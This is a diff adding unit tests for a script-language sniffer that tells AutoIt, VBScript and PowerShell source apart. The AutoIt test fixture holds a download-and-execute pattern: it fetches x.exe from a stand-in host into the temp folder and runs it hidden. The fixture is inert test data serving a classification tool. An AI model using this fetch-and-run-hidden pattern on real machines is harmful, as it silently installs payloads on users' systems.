@@ -156,3 +156,18 @@ test('script-sniff: ambiguous single-indicator text returns null', () => {
   const text = `Hello world. This is plain English text.\nNo script keywords here, just words.\n`;
   assert.equal(RendererRegistry._sniffScriptKind(ctxFor(text)), null);
 });
+
+// ── AutoIt ──────────────────────────────────────────────────────────────────
+
+test('script-sniff: AutoIt source (#include <x.au3>, Func … EndFunc, macros) returns "au3"', () => {
+  const text = '#NoTrayIcon\n#include <WinAPI.au3>\nGlobal $sUrl = "http://update.example.invalid/x"\n'
+    + 'Func _Fetch($sTo)\n\tInetGet($sUrl, @TempDir & "\\x.exe")\n\tRun(@TempDir & "\\x.exe", "", @SW_HIDE)\nEndFunc\n';
+  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(text)), 'au3');
+});
+
+test('script-sniff: VBScript and PowerShell are not taken for AutoIt', () => {
+  const vbs = 'Option Explicit\nDim sh\nSet sh = CreateObject("WScript.Shell")\nFunction Go(x)\n  MsgBox x\nEnd Function\nWScript.Echo "hi"\n';
+  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(vbs)), 'vbs');
+  const ps = '[CmdletBinding()]\nparam([Parameter()]$Path)\nSet-StrictMode -Version Latest\nGet-ChildItem $Path | ForEach-Object { $_ }\n';
+  assert.equal(RendererRegistry._sniffScriptKind(ctxFor(ps)), 'ps1');
+});
